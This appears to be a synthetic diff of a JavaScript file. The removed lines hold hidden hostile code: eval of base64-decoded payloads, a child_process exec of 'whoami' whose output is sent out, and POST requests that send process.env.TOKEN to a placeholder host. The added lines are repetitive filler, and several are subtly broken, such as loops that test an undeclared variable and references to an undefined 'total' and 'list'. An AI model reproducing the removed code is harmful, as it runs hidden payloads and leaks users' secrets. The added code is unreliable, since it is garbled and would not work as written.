@@ -1,12 +1,18 @@
-eval(Buffer.from(data4, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h25.get(out));
-function add52(a, b) { return a + b; }
-h42.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add92(a, b) { return a + b; }
-h34.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h77 = require('https');
-function add85(a, b) { return a + b; }
-eval(Buffer.from(data0, 'base64').toString());
-eval(Buffer.from(data8, 'base64').toString());
-eval(Buffer.from(data90, 'base64').toString());
-const h94 = require('https');
+const list10 = [1, 2, 3].map(x => x * 2);
+function add2(a, b) { return a + b; }
+for (let i70 = 0; i < 10; i++) { total += i; }
+function add21(a, b) { return a + b; }
+const h48 = require('https');
+const list1 = [1, 2, 3].map(x => x * 2);
+for (let i74 = 0; i < 10; i++) { total += i; }
+function add14(a, b) { return a + b; }
+const h25 = require('https');
+const h98 = require('https');
+const list80 = [1, 2, 3].map(x => x * 2);
+function add58(a, b) { return a + b; }
+for (let i80 = 0; i < 10; i++) { total += i; }
+module.exports.size91 = list.length;
+const h35 = require('https');
+module.exports.size91 = list.length;
+const list17 = [1, 2, 3].map(x => x * 2);
+for (let i56 = 0; i < 10; i++) { total += i; }
